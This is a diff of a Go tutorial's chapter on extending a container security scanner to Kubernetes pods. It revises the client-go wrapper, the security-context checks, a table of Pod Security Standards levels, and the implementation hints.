+- Coverage tells you which code no test runs. `go test -coverpkg=./internal/... -coverprofile=coverage.out ./...` and `go tool cover -html=coverage.out` show it. It does not tell you whether a test would notice a mistake, which is what step 3 is for
+- Remove what a test creates with `t.Cleanup`, not with `defer`. A deferred call does not wait for parallel subtests
+- `t.Context()` is already canceled when the cleanup runs. That is why the example uses `context.Background()` there
 
 ### Challenge 4.3: Kubernetes Support
 
@@ -1319,7 +963,7 @@ go tool cover -func=coverage.out | grep total
 Extend scanner to work with Kubernetes pods, analyzing containers via K8s API instead of Docker API.
 
 **Why it matters:**
-Production deployments use Kubernetes. Need to scan pods, check Pod Security Standards, validate security contexts.
+Many production deployments use Kubernetes, and the same mistakes exist there: privileged containers, host namespaces, mounted host paths.
 
 **Kubernetes-specific checks:**
 
@@ -1327,268 +971,112 @@ Production deployments use Kubernetes. Need to scan pods, check Pod Security Sta
 2. hostNetwork, hostPID, hostIPC enabled
 3. Capabilities added beyond defaults
 4. securityContext missing or permissive
-5. Service accounts with excessive permissions
-6. Pod Security Standards violations
+5. Which of the Pod Security Standards a pod meets
 
 **Where to start:**
 Create `internal/k8s/` package with Kubernetes client wrapper.
 ```go
 // internal/k8s/client.go
+package k8s
+
 import (
+    "context"
+    "fmt"
+
+    v1 "k8s.io/api/core/v1"
+    metav1 "k8s.io/apimachinery/pkg/apis/meta/v1"
     "k8s.io/client-go/kubernetes"
-    "k8s.io/client-go/rest"
+    "k8s.io/client-go/tools/clientcmd"
 )
 
 type Client struct {
-    clientset *kubernetes.Clientset
+    clientset kubernetes.Interface
 }
 
-func NewClient() (*Client, error) {
-    // In-cluster config (when running as pod)
-    config, err := rest.InClusterConfig()
+func NewClient(kubeconfig string) (*Client, error) {
+    rules := clientcmd.NewDefaultClientConfigLoadingRules()
+    rules.ExplicitPath = kubeconfig
+
+    config, err := clientcmd.NewNonInteractiveDeferredLoadingClientConfig(
+        rules,
+        &clientcmd.ConfigOverrides{},
+    ).ClientConfig()
     if err != nil {
-        // Fallback to kubeconfig
-        config, err = clientcmd.BuildConfigFromFlags("", kubeconfig)
+        return nil, fmt.Errorf("loading kubeconfig: %w", err)
     }
-    
+
     clientset, err := kubernetes.NewForConfig(config)
+    if err != nil {
+        return nil, fmt.Errorf("creating kubernetes client: %w", err)
+    }
     return &Client{clientset: clientset}, nil
 }
-```
 
-**Create Kubernetes analyzer:**
-
-File: `internal/analyzer/kubernetes.go`
-```go
-type KubernetesAnalyzer struct {
-    client *k8s.Client
-}
-
-func (a *KubernetesAnalyzer) Analyze(ctx context.Context) (finding.Collection, error) {
-    pods, err := a.client.ListPods(ctx, metav1.ListOptions{})
+func (c *Client) ListPods(ctx context.Context) ([]v1.Pod, error) {
+    pods, err := c.clientset.CoreV1().
+        Pods(metav1.NamespaceAll).
+        List(ctx, metav1.ListOptions{})
     if err != nil {
-        return nil, err
+        return nil, fmt.Errorf("listing pods: %w", err)
     }
-    
-    var findings finding.Collection
-    for _, pod := range pods.Items {
-        findings = append(findings, a.analyzePod(pod)...)
-    }
-    
-    return findings, nil
-}
-
-func (a *KubernetesAnalyzer) analyzePod(pod v1.Pod) finding.Collection {
-    var findings finding.Collection
-    
-    target := finding.Target{
-        Type: finding.TargetPod,
-        Name: pod.Namespace + "/" + pod.Name,
-        ID:   string(pod.UID),
-    }
-    
-    // Check pod-level security context
-    if pod.Spec.HostNetwork {
-        f := finding.New("K8S-PSS-BASELINE", "Pod uses host network", 
-            finding.SeverityHigh, target).
-            WithDescription("hostNetwork: true gives pod access to host's network stack.")
-        findings = append(findings, f)
-    }
-    
-    // Check each container
-    for _, container := range pod.Spec.Containers {
-        findings = append(findings, a.analyzeContainer(target, container)...)
-    }
-    
-    return findings
-}
-
-func (a *KubernetesAnalyzer) analyzeContainer(
-    podTarget finding.Target, 
-    container v1.Container,
-) finding.Collection {
-    var findings finding.Collection
-    
-    // Check security context
-    if container.SecurityContext != nil {
-        if container.SecurityContext.Privileged != nil && 
-           *container.SecurityContext.Privileged {
-            f := finding.New("K8S-PRIVILEGED", "Privileged container in pod", 
-                finding.SeverityCritical, podTarget).
-                WithDescription("Container " + container.Name + " runs as privileged.")
-            findings = append(findings, f)
-        }
-        
-        // Check capabilities
-        if container.SecurityContext.Capabilities != nil {
-            for _, cap := range container.SecurityContext.Capabilities.Add {
-                capInfo, exists := rules.GetCapabilityInfo(string(cap))
-                if exists && capInfo.Severity >= finding.SeverityHigh {
-                    f := finding.New("K8S-CAP-ADD", "Dangerous capability added",
-                        capInfo.Severity, podTarget).
-                        WithDescription("Container " + container.Name + 
-                            " adds capability " + string(cap))
-                    findings = append(findings, f)
-                }
-            }
-        }
-    }
-    
-    // Check if running as root
-    if container.SecurityContext == nil || 
-       container.SecurityContext.RunAsNonRoot == nil ||
-       !*container.SecurityContext.RunAsNonRoot {
-        f := finding.New("K8S-ROOT-USER", "Container may run as root",
-            finding.SeverityMedium, podTarget).
-            WithDescription("Container " + container.Name + 
-                " does not enforce non-root user.")
-        findings = append(findings, f)
-    }
-    
-    return findings
+    return pods.Items, nil
 }
 ```
 
-**Pod Security Standards mapping:**
+With an empty path, this finds the same configuration as `kubectl`: `$KUBECONFIG`, then `~/.kube/config`, and inside a pod its service account.
+
+**Reading a security context:**
+
+Most fields are pointers, because "not set" is different from "false". And a pod can set defaults for its containers. A check that looks only at the container reports pods that are fine:
 ```go
-// internal/k8s/pss.go
-type PodSecurityStandard string
+// internal/analyzer/kubernetes.go
+func isPrivileged(c v1.Container) bool {
+    return c.SecurityContext != nil &&
+        c.SecurityContext.Privileged != nil &&
+        *c.SecurityContext.Privileged
+}
 
-const (
-    PSSPrivileged PodSecurityStandard = "privileged"
-    PSSBaseline   PodSecurityStandard = "baseline"
-    PSSRestricted PodSecurityStandard = "restricted"
-)
-
-func EvaluatePSS(pod v1.Pod) (PodSecurityStandard, []string) {
-    violations := []string{}
-    
-    // Privileged: no restrictions
-    // Baseline: minimal restrictions
-    // Restricted: hardened configuration
-    
-    // Check baseline violations
-    if pod.Spec.HostNetwork {
-        violations = append(violations, "hostNetwork must be false")
+func runsAsNonRoot(pod v1.Pod, c v1.Container) bool {
+    if c.SecurityContext != nil && c.SecurityContext.RunAsNonRoot != nil {
+        return *c.SecurityContext.RunAsNonRoot
     }
-    if pod.Spec.HostPID {
-        violations = append(violations, "hostPID must be false")
-    }
-    if pod.Spec.HostIPC {
-        violations = append(violations, "hostIPC must be false")
-    }
-    
-    // If baseline violated, return baseline
-    if len(violations) > 0 {
-        return PSSBaseline, violations
-    }
-    
-    // Check restricted violations
-    for _, container := range pod.Spec.Containers {
-        if container.SecurityContext == nil {
-            violations = append(violations, container.Name + ": missing securityContext")
-            continue
-        }
-        
-        if container.SecurityContext.AllowPrivilegeEscalation == nil ||
-           *container.SecurityContext.AllowPrivilegeEscalation {
-            violations = append(violations, container.Name + 
-                ": allowPrivilegeEscalation must be false")
-        }
-        
-        if container.SecurityContext.RunAsNonRoot == nil ||
-           !*container.SecurityContext.RunAsNonRoot {
-            violations = append(violations, container.Name + 
-                ": runAsNonRoot must be true")
-        }
-        
-        if container.SecurityContext.SeccompProfile == nil ||
-           container.SecurityContext.SeccompProfile.Type != v1.SeccompProfileTypeRuntimeDefault {
-            violations = append(violations, container.Name + 
-                ": seccompProfile must be RuntimeDefault")
-        }
-    }
-    
-    if len(violations) > 0 {
-        return PSSRestricted, violations
-    }
-    
-    return PSSRestricted, nil
+    return pod.Spec.SecurityContext != nil &&
+        pod.Spec.SecurityContext.RunAsNonRoot != nil &&
+        *pod.Spec.SecurityContext.RunAsNonRoot
 }
 ```
 
-**CLI integration:**
-```go
-// cmd/docksec/main.go
-func newScanCmd(cfg *config.Config) *cobra.Command {
-    cmd := &cobra.Command{
-        Use:   "scan",
-        Short: "Scan containers for security issues",
-        RunE:  runScan,
-    }
-    
-    flags := cmd.Flags()
-    flags.StringSliceVarP(&cfg.Targets, "target", "t", []string{"all"},
-        "Scan targets: docker, kubernetes, all")
-    flags.BoolVar(&cfg.K8sEnabled, "k8s", false, "Enable Kubernetes scanning")
-    flags.StringVar(&cfg.Kubeconfig, "kubeconfig", "", "Path to kubeconfig")
-    
-    return cmd
-}
-```
+**Pod Security Standards:**
 
-**Example output:**
-```
-Scanning Kubernetes cluster...
-Namespace: default
+Kubernetes defines three levels, and each includes the one before it:
 
-[CRITICAL] Privileged container in pod
-  Pod: default/nginx-deployment-7d6c4f8b9-x7k2m
-  Container: nginx
-  CIS Control: K8S-PRIVILEGED
-  Remediation: Remove privileged: true from securityContext
+| Level | What a pod has to do for it |
+|-------|-----------------------------|
+| privileged | Nothing. Every pod meets this level |
+| baseline | No privileged containers, no host namespaces, no `hostPath` volumes, no added capabilities outside a short list |
+| restricted | Also `runAsNonRoot: true`, `allowPrivilegeEscalation: false`, a seccomp profile of `RuntimeDefault` or `Localhost`, and all capabilities dropped |
 
-[HIGH] Pod uses host network
-  Pod: default/monitoring-agent-dw8qz
-  PSS Violation: Baseline
-  Remediation: Set hostNetwork: false
-
-[MEDIUM] Container may run as root
-  Pod: default/web-app-5b8c9d6f4-mz3lp
-  Container: app
-  PSS Violation: Restricted
-  Remediation: Set securityContext.runAsNonRoot: true
-
-Summary:
-  Pods scanned: 47
-  PSS Restricted: 12
-  PSS Baseline: 23
-  PSS Privileged: 12
-  Total findings: 89
-```
+The [full list](https://kubernetes.io/docs/concepts/security/pod-security-standards/) is longer. Report the highest level a pod meets and what keeps it from the next one. A pod with `hostNetwork: true` is at the privileged level, because it violates baseline.
 
 **Implementation steps:**
 
-1. Add k8s.io/client-go dependency
-2. Create k8s client wrapper
-3. Implement Kubernetes analyzer
-4. Add PSS evaluation logic
-5. Extend Target type for pods
-6. Add K8s-specific CIS controls
+1. Add the k8s.io/client-go dependency and the client wrapper
+2. Add a `TargetPod` type and a `kubernetes` target with a `--kubeconfig` flag. Leave the target out of `all`, because most Docker hosts have no cluster
+3. Implement the analyzer, with rule IDs such as `K8S-PRIVILEGED`. The CIS Docker Benchmark does not cover pods, so there is no control to attach
+4. Reuse `rules.GetCapabilityInfo` and `rules.GetPathInfo` for `capabilities.add` and `hostPath`
+5. Determine the Pod Security level
 
 **Hints:**
-- Use k8s.io/client-go v0.28.0 or later
-- Handle both in-cluster and kubeconfig authentication
-- Pod security context is different from container security context
-- Some checks apply to pod, some to containers
-- Watch for nil pointer dereference (many K8s fields are pointers)
+- `go get k8s.io/client-go` can raise the Go version in `go.mod`. Pick an older release of it if you do not want that
+- Look at `initContainers` and `ephemeralContainers` too. A privileged init container is as dangerous as any other
+- `k8s.io/client-go/kubernetes/fake` has a client for tests. It implements `kubernetes.Interface`, which is why the wrapper has a field of that type
+- Pods of a Deployment are all alike. Report the owner from `OwnerReferences` once, not every replica
 
 **Going deeper:**
 - Add NetworkPolicy analysis (check for default deny)
-- Scan PodSecurityPolicy/PodSecurityAdmission configs
+- Check the `pod-security.kubernetes.io/enforce` label of each namespace, which is how a cluster enforces the standards
 - Check RBAC permissions (overly permissive service accounts)
-- Validate admission controller configurations
-- Scan Helm charts before deployment
+- Scan the output of `helm template` before deployment
 
 ## Bonus Challenges
 
@@ -1598,7 +1086,7 @@ Integrate with Trivy or Grype to add vulnerability scanning.
 
 ### Bonus 2: Compliance Report Generator
 
-Generate compliance reports for SOC2, PCI-DSS, HIPAA based on findings.
+Map the findings to the requirements of a standard such as PCI DSS, and generate a report for an auditor.
 
 ### Bonus 3: Machine Learning Anomaly Detection
 
